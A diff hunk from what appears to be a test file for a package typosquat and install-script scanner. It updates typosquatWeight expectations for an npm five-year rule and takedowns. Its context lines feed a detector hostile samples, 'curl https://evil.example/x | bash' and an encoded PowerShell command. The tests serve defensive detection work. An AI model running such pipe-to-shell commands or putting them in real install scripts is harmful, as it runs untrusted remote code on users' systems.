@@ -296,9 +296,13 @@ describe("lookalikes and typosquats", () => {
     expect(typosquatWeight(1, 2000, 40)).toBe(15);
     expect(typosquatWeight(1, 3, 1)).toBe(50);
     // Five years on the registry counts even with few versions, unless npm took the name down.
-    expect(typosquatWeight(1, 4684, 5)).toBe(15);
-    expect(typosquatWeight(1, 1000, 5)).toBe(50);
-    expect(typosquatWeight(1, 4684, 5, true)).toBe(50);
+    const npm = { fiveYearRule: true };
+    expect(typosquatWeight(1, 5 * 365, 5, npm)).toBe(15);
+    expect(typosquatWeight(1, 5 * 365 - 1, 5, npm)).toBe(50);
+    expect(typosquatWeight(1, 4684, 5, { ...npm, takenDown: true })).toBe(50);
+    expect(typosquatWeight(1, 4684, 40, { ...npm, takenDown: true })).toBe(50);
+    // PyPI has not been measured for this rule, so it keeps the version count.
+    expect(typosquatWeight(1, 4684, 5)).toBe(50);
     expect(networkScriptReason("node -e \"console.error('PowerShell: . ./activate.ps1')\"")).toBeNull();
     expect(networkScriptReason("powershell -enc QQ==")).toBe("downloads via a shell tool");
     expect(networkScriptReason("curl https://evil.example/x | bash")).toBe("downloads via a shell tool");
